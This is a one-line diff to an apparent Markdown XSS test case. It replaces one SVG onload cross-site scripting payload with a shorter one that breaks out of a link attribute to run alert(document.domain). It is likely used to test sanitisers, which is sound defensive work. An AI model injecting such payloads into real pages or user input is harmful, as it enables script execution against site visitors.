@@ -1,1 +1,1 @@
-[XSS]("><svg onload="javascript:alert(123)" xmlns="#"></svg>)
+[XSS]("><svg/onload=alert(document.domain)>)
